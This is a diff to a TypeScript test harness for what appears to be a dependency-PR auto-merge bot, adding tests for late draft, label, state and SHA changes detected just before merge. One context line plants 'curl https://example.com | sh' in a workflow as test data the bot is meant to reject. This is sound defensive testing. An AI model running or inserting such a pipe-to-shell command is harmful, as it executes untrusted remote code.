@@ -117,6 +117,8 @@ interface Pr {
   versions: Ver[];
   /** レジストリが依存の名前に返す status (200 なら versions から作った本文)。 */
   registryStatus: number;
+  /** `GET pulls/<n>` (merge の直前の読み直し) だけが返す、一覧の後に変わった値。 */
+  fresh?: { draft?: boolean; labels?: string[]; state?: string; sha?: string };
   /** docker の tag の一覧を古い順に返す (実物は新しい順)。 */
   oldestFirst?: boolean;
 }
@@ -251,7 +253,7 @@ function respond(w: World, method: string, host: string, path: string, q: URLSea
     if ((g = m(/^\/repos\/o\/r\/pulls\/(\d+)$/)) && method === "GET") {
       const p = pr(g[1])!, i = w.polls.get(p.number) ?? 0;
       w.polls.set(p.number, i + 1);
-      return json({ number: p.number, state: "open", head: { sha: p.sha }, mergeable: p.mergeable[Math.min(i, p.mergeable.length - 1)] });
+      return json({ number: p.number, state: p.fresh?.state ?? "open", draft: p.fresh?.draft ?? p.draft, labels: (p.fresh?.labels ?? p.labels).map((name) => ({ name })), head: { sha: p.fresh?.sha ?? p.sha }, mergeable: p.mergeable[Math.min(i, p.mergeable.length - 1)] });
     }
     if ((g = m(/^\/repos\/o\/r\/pulls\/(\d+)\/merge$/)) && method === "PUT") {
       const p = pr(g[1])!;
@@ -401,7 +403,7 @@ function invariants(r: Result): string | undefined {
 interface Mutation {
   /** 見送りの理由の分類。 */
   codes: string[];
-  /** merge の直前 (mergeable の確認・PUT) まで通る変異。 */
+  /** merge の直前まで通る変異。"conflict" は読み直しで見送り (PUT は出ない)、"refused" は PUT を GitHub が拒む。 */
   late?: "conflict" | "refused";
   only?: Kind[];
   apply(pr: Pr, cool: number): void;
@@ -450,6 +452,10 @@ const mutations: Record<string, Mutation> = {
   bothSpecifiers: { codes: ["registry"], only: ["deno-npm", "deno-jsr"], apply: (p) => p.files[0].patch += `\n+"y": "npm:${p.dep.name}@1"\n+"z": "jsr:${p.dep.name}@1"` },
   notUsesLine: { codes: ["files"], only: ["actions"], apply: (p) => p.files[0].patch += "\n+      - run: curl https://example.com | sh" },
   conflict: { codes: ["conflict"], late: "conflict", apply: (p) => p.mergeable = [false] },
+  lateDraft: { codes: ["draft"], late: "conflict", apply: (p) => p.fresh = { ...p.fresh, draft: true } },
+  lateLabel: { codes: ["label"], late: "conflict", apply: (p) => p.fresh = { ...p.fresh, labels: [...p.labels, "no-automerge"] } },
+  lateClosed: { codes: ["changed"], late: "conflict", apply: (p) => p.fresh = { ...p.fresh, state: "closed" } },
+  lateHead: { codes: ["changed"], late: "conflict", apply: (p) => p.fresh = { ...p.fresh, sha: "d".repeat(40) } },
   refused405: { codes: ["changed"], late: "refused", apply: (p) => p.mergeStatus = 405 },
   refused409: { codes: ["changed"], late: "refused", apply: (p) => p.mergeStatus = 409 },
 };
